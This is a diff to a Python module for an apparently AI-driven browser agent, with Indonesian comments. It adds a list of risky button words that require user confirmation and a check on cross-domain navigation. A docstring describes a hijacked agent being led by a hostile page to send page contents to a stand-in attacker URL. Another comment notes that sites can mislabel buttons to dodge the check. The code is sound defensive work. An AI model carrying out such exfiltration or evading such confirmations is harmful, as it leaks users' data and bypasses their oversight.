@@ -18,6 +18,56 @@ browser — pytest tidak menjangkau perilaku Chrome.
 from __future__ import annotations
 
 import re
+from urllib.parse import urlparse
+
+# Kata yang membuat sebuah klik perlu ditanyakan lebih dulu.
+#
+# Dicocokkan sebagai POTONGAN, bukan kata utuh — dan itu kebalikan dari aturan
+# di permissions.py, dengan sengaja. Di sana kecocokan longgar MEMBEBASKAN
+# sesuatu ("ls" ikut membebaskan "lsof"), jadi harus ketat. Di sini kecocokan
+# longgar MENAHAN sesuatu, jadi kelewat waspada cuma berarti satu dialog yang
+# tidak perlu — sementara kelewat longgar berarti transaksi yang tidak pernah
+# ditanyakan.
+#
+# BATAS REM INI: teks tombol ditulis oleh situsnya sendiri. Situs yang
+# memusuhi pengguna bisa menamai tombol transfernya "Lanjut". Rem ini
+# menangkap salah dengar dan kecelakaan, bukan situs jahat — lihat spec
+# bagian 5.2, dan peringatan soal akun bank di config/lyra.toml.
+_KATA_BAHAYA = (
+    "bayar", "beli", "checkout", "pesan", "hapus", "kirim", "transfer",
+    "konfirmasi", "submit", "langgan",
+    "pay", "buy", "order", "delete", "remove", "send", "confirm",
+    "purchase", "subscribe",
+)
+
+
+def tombol_berbahaya(label: str) -> bool:
+    """Perlukah klik ini ditanyakan lebih dulu ke pengguna?"""
+    return any(k in (label or "").lower() for k in _KATA_BAHAYA)
+
+
+def _domain(url: str) -> str:
+    host = (urlparse(url or "").hostname or "").lower()
+    return host[4:] if host.startswith("www.") else host
+
+
+def lintas_domain(sekarang: str, tujuan: str) -> bool:
+    """Apakah perpindahan ini keluar dari domain yang sedang dibuka?
+
+    Pengguna menolak daftar putih domain saat brainstorming, jadi ini
+    satu-satunya yang menahan data keluar. Halaman yang membajak pengemudi
+    bisa mencoba "https://penyerang/?data=<isi halaman>", dan dialognya
+    menampilkan alamat lengkap sehingga upaya itu terlihat.
+
+    Subdomain yang berbeda dihitung berbeda, dan alamat tanpa host — file:,
+    javascript: — selalu dianggap lintas. Keduanya bertanya lebih sering
+    daripada perlu, dan itu arah salah yang benar untuk sebuah rem.
+    """
+    d_tujuan = _domain(tujuan)
+    if not d_tujuan:
+        return True
+    return _domain(sekarang) != d_tujuan
+
 
 # "[WEB tujuan]" atau "[WEB https://... | tujuan]"
 #
